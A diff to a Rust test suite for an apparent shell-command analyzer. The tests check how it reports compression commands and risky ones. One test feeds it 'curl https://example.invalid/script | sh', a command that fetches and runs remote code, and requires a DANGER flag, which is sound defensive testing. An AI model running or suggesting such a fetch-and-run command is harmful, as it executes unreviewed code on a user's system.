@@ -25,7 +25,11 @@ fn analysis_never_dispatches_or_opens_redirects() {
     }
     assert!(review("echo $(touch marker)").contains("No script commands executed"));
     assert!(review("missing-tool argument").contains("not found in PATH"));
-    assert!(review("curl https://example.invalid/script | sh").contains("network: requested"));
+    let pipe = review("curl https://example.invalid/script | sh");
+    assert!(
+        pipe.contains("network: requested") && pipe.contains("DANGER"),
+        "{pipe}"
+    );
 }
 
 fn symbolic(text: &str) -> String {
@@ -120,5 +124,49 @@ fn package_scope_agrees_in_both_analyzers() {
                 "{text}: {report}"
             );
         }
+    }
+}
+
+#[test]
+fn compression_tracks_destinations_and_input_removal() {
+    for (text, action, output, remove) in [
+        ("zip -r bundle.zip data", "compress", "bundle.zip", false),
+        (
+            "unzip bundle.zip -d /usr/local/bin",
+            "extract archive",
+            "write_system_bin",
+            false,
+        ),
+        ("gzip data", "compress", "data.gz", true),
+        ("gunzip data.gz", "decompress", "data", true),
+        ("bzip2 -k data", "compress", "data.bz2", false),
+        ("bunzip2 data.bz2", "decompress", "data", true),
+    ] {
+        for report in [review(text), symbolic(text)] {
+            assert!(
+                report.contains(action) && report.contains(output),
+                "{text}: {report}"
+            );
+            assert_eq!(
+                report.contains("delete_file") || report.contains("removes original"),
+                remove,
+                "{text}: {report}"
+            );
+        }
+    }
+    for text in [
+        "gzip -dc data.gz",
+        "zcat data.gz",
+        "unzip -p data.zip",
+        "bzip2 -c data",
+    ] {
+        let report = review(text);
+        assert!(
+            report.contains("read_file")
+                && !report.contains("write_file")
+                && !report.contains("delete_file"),
+            "{text}: {report}"
+        );
+        assert!(symbolic(text).contains("writes 0"), "{text}");
     }
 }
